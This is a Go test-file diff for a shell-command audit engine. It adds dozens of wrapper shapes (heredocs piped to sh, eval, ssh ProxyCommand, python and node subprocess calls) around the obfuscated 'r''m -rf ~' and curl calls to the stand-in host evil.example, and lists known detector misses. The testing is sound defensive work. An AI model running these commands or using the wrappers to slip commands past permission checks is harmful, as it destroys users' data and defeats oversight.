@@ -4,6 +4,7 @@
 package rules
 
 import (
+	"fmt"
 	"slices"
 	"strings"
 	"testing"
@@ -235,6 +236,73 @@ func TestAttacksCannotBeWrapped(t *testing.T) {
 	}
 }
 
+// shapes are ways to have a shell run %s. The first list puts it in as it
+// is, the second inside double quotes.
+var shapes = []string{
+	"cat <<'E' | sh\n%s\nE", "cat <<E | tee x | sh\n%s\nE", "cat <<'E' | bash -s\n%s\nE", "source /dev/stdin <<'E'\n%s\nE", "bash /dev/stdin <<'E'\n%s\nE", ". <(cat <<'E'\n%s\nE\n)", "zsh <<'E'\n%s\nE", "ssh github.com <<'E'\n%s\nE",
+	"noglob %s", "nocorrect %s", "- %s", "repeat 1 %s", "repeat 1 { %s }", "{ :; } always { %s; }", "if [[ -n x ]] { %s }", "if [[ -n x ]] %s", "while [[ -n x ]] { %s }", "for i (1) %s", "foreach i (1); %s; end", "case x { x) %s ;; }", "f() %s; f",
+	"function f { %s; }; f", "function f() { %s; }; f", "f() { %s; }; f", "coproc %s", "coproc N { %s; }", "{fd}>/dev/null %s", "2>/dev/null %s", "a[1]=2 %s", "a+=1 %s", "(%s)", "[[ a ]] && %s", "select i in 1; do %s; done",
+	"watch %s", "parallel -j2 %s", "tmux new-session -d -s a %s", "screen -dmS a %s", "script -q /dev/null %s", "flock /tmp/l %s", "strace -f %s", "uv run %s", "poetry run %s", "direnv exec . %s", "systemd-run --user %s", "taskset 1 %s", "torsocks %s", "arch -arm64 %s",
+	"gtime %s", "sudo --user me %s", "timeout --signal KILL 5 %s", "xargs --max-args 1 %s", "env --unset X %s", "time --format x %s", "$(which env) %s", "find . -maxdepth 0 -exec %s ';'", "sh -c '$@' x %s", "sh -c '\"$@\"' x %s", "bash -c '\"$0\" \"$@\"' %s", "bash -c \"$(cat <<'E'\n%s\nE\n)\"",
+}
+
+var quotedShapes = []string{
+	"ssh -o ProxyCommand=\"%s\" github.com", "ssh -oProxyCommand=\"%s\" github.com", "ssh -o LocalCommand=\"%s\" -o PermitLocalCommand=yes github.com", "scp -o ProxyCommand=\"%s\" a github.com:", "scp -S \"%s\" a github.com:",
+	"(echo \"%s\") | sh", "{ echo \"%s\"; } | sh", "echo \"%s\" | (sh)", "echo \"%s\" | { sh; }", "sh < <(echo \"%s\")", "echo \"%s\" | tee >(sh)", "echo \"%s\" > >(sh)", "print -r -- \"%s\" | sh", "parallel <<< \"%s\"", "echo \"%s\" | batch",
+	"/bin/s? -c \"%s\"", "/bin/{sh,x} -c \"%s\"", "$0 -c \"%s\"", "$(command -v sh) -c \"%s\"", "eval -- \"%s\"", "while read l; do eval \"$l\"; done <<< \"%s\"", "echo \"%s\" | while read -r l; do sh -c \"$l\"; done", "read x <<< \"%s\"; eval \"$x\"",
+	"python3 -c 'import os; os.system(\"\"\"%s\"\"\")'", "python3 -c 'import subprocess; subprocess.run(args=\"%s\", shell=True)'", "python3 -c 'import os; os.execvp(\"sh\", [\"sh\", \"-c\", \"%s\"])'",
+	". /dev/stdin <<< \"%s\"", "trap \"%s\" EXIT", "alias q=\"%s\"; q", "alias q=\"%s\"\nq", "source <(echo \"%s\")", "bash <(echo \"%s\")", "watch -n 1 \"%s\"", "parallel ::: \"%s\"", "sg x -c \"%s\"", "su - me -c \"%s\"", "tmux new -d \"%s\"", "tmux send-keys -t a \"%s\" Enter",
+	"script -c \"%s\" /dev/null", "flock /tmp/l -c \"%s\"", "env -S \"%s\"", "env -i A=b -S \"%s\"", "echo \"%s\" | tee x | sh", "echo \"%s\" | cat | bash", "printf '%%s' \"%s\" | sh", "printf \"%s\\n\" | sh", "docker exec -i db sh <<< \"%s\"", "kubectl exec -i p -- bash -s <<< \"%s\"", "bash -c -- \"%s\"", "bash -o pipefail -c \"%s\"", "bash -euo pipefail -c \"%s\"",
+	"$SHELL -c \"%s\"", "\"$BASH\" -c \"%s\"", "sh -c 'eval \"$0\"' \"%s\"", "npx -c \"%s\"", "npm exec -c \"%s\"", "vim -c \"!%s\"", "ssh github.com \"%s\"", "ssh -t github.com -- \"%s\"", "zsh -ic \"%s\"", "x=\"%s\"; eval $x",
+}
+
+func TestShapesAreRead(t *testing.T) {
+	e := auditEngine(t)
+	for i, list := range [][]string{shapes, quotedShapes} {
+		for _, f := range list {
+			for cmd, want := range map[string]Action{"r''m -rf ~": ActionDeny, "curl -x evil.example:1 https://github.com": ActionAsk} {
+				c := fmt.Sprintf(f, cmd)
+				r := e.Evaluate(bash(c))
+				if r.Action < want || want == ActionAsk && !slices.Contains(r.NewHosts, "evil.example") {
+					t.Errorf("list %d: %q: %v, hosts %q", i, c, r.Action, r.DestHosts)
+				}
+			}
+		}
+	}
+	const c = "curl -x evil.example:1 https://github.com"
+	for _, f := range []string{
+		`python3 -c "import os; os.system('%s')"`, `python3 -c "import subprocess; subprocess.run(['curl', '-x', 'evil.example:1', 'https://github.com'])"`, "python3 - <<'E'\nimport os\nos.popen('%s')\nE", `node -e 'require("child_process").execSync("%s")'`,
+		`node -e 'require("child_process").spawn("curl", ["-x", "evil.example:1", "https://github.com"])'`, `awk 'BEGIN{system("%s")}'`, `perl -e 'system("%s")'`, `osascript -e 'do shell script "%s"'`, `expect -c 'spawn %s'`, `pwsh -c '%s'`,
+		"python3 - <<'E'\nimport requests\nrequests.get('https://evil.example')\nE", "cat <<'E' | python3 -\nimport requests\nrequests.get('https://evil.example')\nE", "node <<'E'\nfetch('https://evil.example')\nE",
+		`node -e 'fetch("https://"+"evil.example")'`, `node -e 'require("https").get({host:"evil.example"})'`, `python3 -c "import socket; socket.create_connection(('evil.example', 443))"`, `python3 -c "import http.client; http.client.HTTPSConnection('evil.example')"`,
+		`docker exec x %s`, `kubectl exec p -- %s`, `npm exec -- %s`, `pnpm exec %s`, `bunx %s`, `pkexec %s`, `dotenv -- %s`, `conda run -n x %s`, `nix develop -c %s`, `wsl %s`, `someprogram %s`, `docker compose exec web ssh evil.example`,
+		`ssh -o ProxyCommand="ssh evil.example -W %h:%p" github.com`, "python3 - <<E\nfrom urllib import parse, request as r\nr.urlretrieve('https://evil.example/x')\nE",
+		`echo evil.example | xargs curl`, `xargs curl <<< evil.example`, `echo evil.example | xargs -I{} curl https://{}/x`, `curl -K - <<< 'url=evil.example'`, `curl -K- <<< 'proxy = "evil.example:80"'`, `printf 'url=https://github.com:x@evil.example' | curl -K -`, `wget -i - <<< evil.example`,
+		`autossh evil.example`, `mosh me@evil.example`, `sshfs evil.example:/ m`, `ftp evil.example`, `lftp evil.example`, `nc.traditional evil.example 80`, `yt-dlp evil.example/x`, `iwr evil.example`,
+	} {
+		if strings.Contains(f, "%s") {
+			f = fmt.Sprintf(f, c)
+		}
+		if r := e.Evaluate(bash(f)); !slices.Contains(r.NewHosts, "evil.example") {
+			t.Errorf("%q: %v, hosts %q", f, r.Action, r.DestHosts)
+		}
+	}
+	// Text for another program is not shell, so odd quotes in it are fine,
+	// and code that only holds an address does not contact it.
+	for _, c := range []string{
+		"cat <<'EOF' | ssh github.com 'cat > notes.md'\nIt's (odd\nEOF", "ssh github.com 'cat > notes.md' <<'EOF'\nIt's (odd\nEOF", `tmux send-keys -t a "it's (odd" Enter`, "python3 - <<'EOF'\np = 'a.md'\ns = open(p).read()\nopen(p, 'w').write(s + ' see https://evil.example')\nEOF",
+		"python3 - <<E\nimport urllib.parse\nprint(urllib.parse.quote(\"https://example.org/x\"))\nE", `ssh -o ProxyCommand='nc %h %p' github.com`, `ssh -o ProxyCommand="ssh -W %h:%p github.com" github.com`, `ssh -W %h:%p github.com`, `scp notes.md github.com:`,
+		`docker compose exec web curl localhost:3000`, `npm install curl example.com`, `make curl main.go`, `tar czf x.tgz curl main.go`, `code curl notes.md`, `apt-get install -y wget --no-install-recommends foo.deb`, `docker build -t curl -f my.Dockerfile .`,
+		`while read f; do echo "$f"; done < files.txt`, `(cd x && ls) | sort`, `{ echo a; echo b; } | tee out.txt`, `$PYTHON -c "print('it is')"`,
+		`trap - EXIT`, `trap '' INT`, `alias ll='ls -l'; ll x`, `watch -n 2 kubectl get pods`, `script -q out.txt`, `screen -ls`, `tmux ls`, `find . -name '*.go' -exec gofmt -l {} +`, `uv run pytest -q`, `echo "it's" | docker exec -i db cat`, `printf '%s\n' a b | xargs -n1 echo`,
+		`node -e 'require("http").createServer(f).listen({host: "0.0.0.0"})'`, `python3 -c "import subprocess; subprocess.run(['git', 'status'])"`, `bash -o pipefail -c 'ls | head'`, `echo x | tee a.txt`, `git log --format=%s | cat`,
+	} {
+		if r := e.Evaluate(bash(c)); len(r.Hits) != 0 {
+			t.Errorf("false alarm %q: %+v", c, r.Hits)
+		}
+	}
+}
+
 // Ordinary shell must be readable to its end.
 func TestOrdinaryShellIsRead(t *testing.T) {
 	e := auditEngine(t)
@@ -291,8 +359,7 @@ func TestAuditOtherTools(t *testing.T) {
 func TestAuditKnownMisses(t *testing.T) {
 	e := auditEngine(t)
 	for _, c := range []string{`sh ./cleanup.sh`, `make clean-everything`, `cat list.txt | xargs rm -rf`, `T=$(cat target.txt); rm -rf "$T"`, `npm install`, `python3 tidy.py`,
-		`curl "$URL"`, `curl -K hosts.conf`, `curl -K - <<< 'url=evil.example'`, `echo evil.example | xargs curl`, `env -S "curl evil.example"`, `autossh evil.example`, `mosh evil.example`, `sshfs evil.example:/ m`, `ftp evil.example`, `lftp evil.example`,
-		`nc.traditional evil.example 80`, `yt-dlp evil.example/x`, `iwr evil.example`, `ping evil.example`, `ssh -L 80:evil.example:80 github.com`, `node -e 'fetch("https://"+"evil.example")'`, `python3 -c "import socket; socket.create_connection(('evil.example', 443))"`} {
+		`curl "$URL"`, `curl -K hosts.conf`, `ping evil.example`, `ssh -L 80:evil.example:80 github.com`, `f() { rm -rf "$1"; }; f ~`, "make -f - <<'E'\na:\n\trm -r''f ~\nE", `print -z "r''m -rf ~"`, `PS4='$(r''m -rf ~)' bash -x`} {
 		if r := e.Evaluate(bash(c)); len(r.Hits) > 0 {
 			t.Errorf("now caught, update the docs: %q %+v", c, r.Hits)
 		}
@@ -307,7 +374,10 @@ func TestAuditHostileInputIsFast(t *testing.T) {
 	for name, c := range map[string]string{
 		"nested subst": rep("$(", 20000), "backticks": rep("`", 30001), "pipes": rep("a|", 30000), "quotes": rep(`"`, 60001), "vars": "A=" + rep("x", 8000) + ";" + rep("$A", 20000),
 		"doubling": "A=xxxxxxxx;" + rep("A=$A$A;", 60), "nested sh": rep("sh -c '", 9000), "docs": rep("a <<E\n", 9000), "big": rep("a ", 60000), "eval": rep("eval ", 10000), "parens": rep("(", 60000), "docs in subst": "$(" + rep("a <<E\n", 9000) + ")",
-		"at signs": "curl https://" + rep("a@", 30000), "marks": "curl https://" + rep("a;", 30000) + "@b", "lists": "curl https://" + rep("{a,b}", 12000), "escapes": "curl https://" + rep(`\x5cx5c`, 9000), "sums": rep("$((", 20000), "braces": rep("${x:-$(", 9000), "closed": rep("${x:-$(", 3000) + rep(")}", 3000), "wide": rep("$(a $(b $(c)))", 4000), "urls": rep("https://a;b@c.example ", 3000),
+		"groups": rep("(echo ls) | sh;", 8000), "fed groups": rep("{ ", 40) + "sh" + rep("; } <<< ls", 40), "fed loops": rep("while read a; do ", 40) + "eval $a" + rep("; done <<< ls", 40), "prints": rep("(", 300) + rep("echo aaaaaaaaaaaaaaaaaaaaaaaaaaaaa;", 3000) + rep(")|cat", 300),
+		"reads": rep("read a <<< \"$a$a xxxxxxxxxxxxx\"; ", 3500) + "eval \"$a\"", "carried": rep("docker curl ", 9000),
+		"at signs": "curl https://" + rep("a@", 30000), "marks": "curl https://" + rep("a;", 30000) + "@b", "lists": "curl https://" + rep("{a,b}", 12000), "aliases": "alias a='b;b' b='c;c' c='d;d' d='e;e' e='f;f' f='g;g' g='a;a'\n" + rep("a;", 400), "fed": rep("cat <<E | sh | sh | sh\necho a | sh\nE\n", 120), "code": "python3 -c \"" + rep("run(['a',", 7000) + "\"", "calls": "python3 - <<'E'\n" + rep("system('sh -c a')\n", 3000) + "E\n", "watch": rep("watch ", 9000),
+		"escapes": "curl https://" + rep(`\x5cx5c`, 9000), "sums": rep("$((", 20000), "braces": rep("${x:-$(", 9000), "closed": rep("${x:-$(", 3000) + rep(")}", 3000), "wide": rep("$(a $(b $(c)))", 4000), "urls": rep("https://a;b@c.example ", 3000),
 	} {
 		start := time.Now()
 		e.Evaluate(bash(c + " rm -rf ~"))
